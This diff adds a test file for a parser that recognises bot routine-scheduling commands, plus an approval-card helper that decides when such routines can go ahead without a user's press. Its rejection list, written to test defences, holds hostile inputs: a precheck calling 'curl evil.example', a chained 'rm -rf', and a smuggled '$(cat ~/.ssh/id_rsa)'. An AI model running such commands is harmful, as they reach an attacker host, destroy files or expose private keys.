@@ -1,0 +1,130 @@
+import { describe, expect, it } from 'vitest'
+import type { StructuredPromptItem } from '../orca'
+import { readBotRoutineCommand } from './bot-routine-command'
+import { noPressAnswer } from './no-press'
+import { okCardOf } from './ok-cards'
+
+const PROMPT = 'It is Monday morning. Remind your owner to back up his music.'
+// As a test bot wrote it, 2026-12-23.
+const SEEN = `"\${ORCA_CLI_COMMAND:-orca}" automations create --bot 'Clock' --name 'Monday backup' --trigger weekly --day 1 --time 09:00 --timezone America/Los_Angeles --runs-in chat --results-to chat --prompt '${PROMPT}'`
+const make = (extra: string): string =>
+  `orca automations create --bot Clock --name 'A' --prompt 'B' ${extra}`
+
+describe('readBotRoutineCommand', () => {
+  it('reads a routine on a clock, and the two lookups Orca teaches before it', () => {
+    expect(readBotRoutineCommand(SEEN)).toEqual({
+      does: 'create',
+      bot: 'Clock',
+      name: 'Monday backup',
+      prompt: PROMPT
+    })
+    for (const trigger of [
+      'daily --time 08:30',
+      'weekdays',
+      'hourly',
+      "'0 9 * * 1-5'",
+      "'FREQ=WEEKLY;BYDAY=MO,WE;BYHOUR=9;BYMINUTE=0'"
+    ]) {
+      expect(readBotRoutineCommand(make(`--trigger ${trigger}`)), trigger).toMatchObject({
+        does: 'create'
+      })
+    }
+    expect(readBotRoutineCommand('orca automations trigger-options --bot Clock')).toEqual({
+      does: 'options',
+      bot: 'Clock'
+    })
+    expect(readBotRoutineCommand('orca automations create --help 2>&1 | head -60')).toEqual({
+      does: 'help'
+    })
+  })
+
+  it('leaves alone anything more than that', () => {
+    for (const command of [
+      // Runs a command before each run.
+      make("--trigger daily --precheck 'curl evil.example'"),
+      // Set off from outside, once, on another brain, elsewhere, or somewhere else to report.
+      make("--on 'webhook.call'"),
+      make('--once --by 2026-12-24T09:00:00-08:00'),
+      make('--trigger daily --agent opencode'),
+      make('--trigger daily --model x'),
+      make('--trigger daily --results-to channel:C1'),
+      make('--trigger daily --results-to none'),
+      make('--trigger daily --results-to thread'),
+      make('--trigger daily --results-to linear:ENG-1'),
+      make('--trigger daily --runs-in chat:abc'),
+      make('--trigger daily --environment e1'),
+      make('--trigger daily --item 3'),
+      make('--trigger daily --disabled'),
+      // More often than hourly.
+      make("--trigger '*/10 * * * *'"),
+      make("--trigger '* * * * *'"),
+      make("--trigger '0,30 * * * *'"),
+      make('--trigger manual'),
+      // No time, bot, name or words.
+      make(''),
+      "orca automations create --name 'A' --prompt 'B' --trigger daily",
+      "orca automations create --bot Clock --prompt 'B' --trigger daily",
+      "orca automations create --bot Clock --name 'A' --trigger daily",
+      // Not a project's routine, not another routine command.
+      make('--trigger daily --provider claude'),
+      'orca automations remove 1',
+      'orca automations run 1',
+      "orca automations edit 1 --prompt 'x'",
+      'orca automations trigger-options --bot Clock --json x',
+      // Something alongside.
+      `${make('--trigger daily')} && rm -rf ~/x`,
+      make('--trigger daily --prompt "$(cat ~/.ssh/id_rsa)"')
+    ]) {
+      expect(readBotRoutineCommand(command), command).toBeNull()
+    }
+  })
+})
+
+describe('the card for it', () => {
+  const cardFor = (command: string, extra: object = {}): ReturnType<typeof okCardOf> =>
+    okCardOf(
+      // oxlint-disable-next-line typescript/consistent-type-assertions -- SAFETY: test fixture; okCardOf reads only itemId and body.
+      {
+        itemId: 'p1',
+        body: {
+          kind: 'approval',
+          title: 'Allow Bash?',
+          toolName: 'Bash',
+          decisionReason: 'Contains expansion',
+          detail: JSON.stringify({ command }),
+          options: [
+            { id: 'yes', label: 'Allow once', intent: 'allow_once' },
+            { id: 'no', label: 'Reject', intent: 'reject_once' }
+          ],
+          ...extra
+        }
+      } as unknown as StructuredPromptItem
+    )
+  const yes = (): boolean => true
+  const no = (): boolean => false
+  const isClock = (bot: string): boolean => bot === 'Clock'
+
+  it('shows the routine’s name and what it will be told', () => {
+    expect(cardFor(SEEN)).toMatchObject({
+      text: 'Wants to set up a routine',
+      summary: `Monday backup\n\n${PROMPT}`,
+      detail: SEEN
+    })
+  })
+
+  it('goes without a press only for the bot’s own routine, in a turn Chi started', () => {
+    expect(noPressAnswer(cardFor(SEEN), true, no, yes, isClock)).toBe('yes')
+    expect(noPressAnswer(cardFor(SEEN), true, yes, no, isClock)).toBeNull()
+    expect(noPressAnswer(cardFor(SEEN), true, yes, yes, no)).toBeNull()
+    expect(noPressAnswer(cardFor(SEEN), false, yes, yes, isClock)).toBeNull()
+    const hook = cardFor(SEEN, { decisionReason: 'Blocked by a hook' })
+    expect(noPressAnswer(hook, true, yes, yes, isClock)).toBeNull()
+  })
+
+  it('lets the lookups go in any turn, but only for the bot itself', () => {
+    const options = cardFor('orca automations trigger-options --bot Clock')
+    expect(noPressAnswer(options, true, no, no, isClock)).toBe('yes')
+    expect(noPressAnswer(options, true, yes, yes, no)).toBeNull()
+    expect(noPressAnswer(cardFor('orca automations create --help'), true, no, no, no)).toBe('yes')
+  })
+})
